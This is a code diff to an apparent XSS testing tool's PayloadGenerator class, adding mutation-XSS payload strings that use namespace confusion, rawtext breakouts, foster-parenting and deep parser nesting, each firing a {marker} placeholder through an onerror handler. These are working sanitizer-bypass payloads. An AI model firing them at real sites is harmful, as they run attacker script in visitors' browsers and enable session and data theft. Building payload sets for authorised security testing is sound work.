@@ -252,6 +252,26 @@ class PayloadGenerator:
         "<frame longdesc=\"javascript:{marker}\">",
         "<frameset longdesc=\"javascript:{marker}\"></frameset>",
         "<map name=x><area href=\"javascript:{marker}\" shape=rect coords=\"0,0,1,1\"></map><img src=x usemap=#x>",
+
+        # --- Mutation XSS (mXSS): namespace confusion, integration points,
+        # rawtext breakouts, engine-deferred re-clone, depth flattening.
+        # Heyes comment-in-attribute (Chrome/Firefox):
+        "<math><mtext><table><mglyph><style><!--</style><img title=\"--><img src=x onerror={marker}>\">",
+        # Heyes CDATA variant (Firefox):
+        "<math><mtext><table><mglyph><style><![CDATA[</style><img title=\"]]></mglyph><img src=x onerror={marker}>\">",
+        # Bentkowski namespace-confusion shape:
+        "<form><math><mtext></form><mglyph><style><!--</style><img src=x onerror={marker}>",
+        # SVG/MathML integration-point breakout:
+        "<svg><p><style><img src=x onerror={marker}></style></p></svg>",
+        # Rawtext/RCDATA closing-tag-in-attribute breakouts:
+        "<noscript><p title=\"</noscript><img src=x onerror={marker}>\">",
+        "<textarea><p title=\"</textarea><img src=x onerror={marker}>\">",
+        # Engine-deferred re-clone (selectedcontent):
+        "<select><button><selectedcontent></selectedcontent></button><option selected><img src=x onerror={marker}>x</option></select>",
+        # Foster-parenting / table repair:
+        "<table><math><mtext><table><mglyph><style><!--</style><img src=x onerror={marker}>",
+        # Depth-limit flattening (browsers cap parser nesting at ~512):
+        "<svg>" * 600 + "<style><img src=x onerror={marker}>",
     ]
 
     # ================================================================
@@ -549,6 +569,11 @@ class PayloadGenerator:
 
         # --- CDATA breakout ---
         "<svg><![CDATA[><img src=x onerror={marker}>]]></svg>",
+
+        # --- Mutation-XSS vectors ---
+        "<svg><foreignObject><xmp><img src=x onerror={marker}></xmp></foreignObject></svg>",
+        "<math><annotation-xml encoding=\"text/html\"><style><img src=x onerror={marker}></style></annotation-xml></math>",
+        "<math><mtext><table><mglyph><style><!--</style><img title=\"--><img src=x onerror={marker}>\">",
     ]
 
     # ================================================================
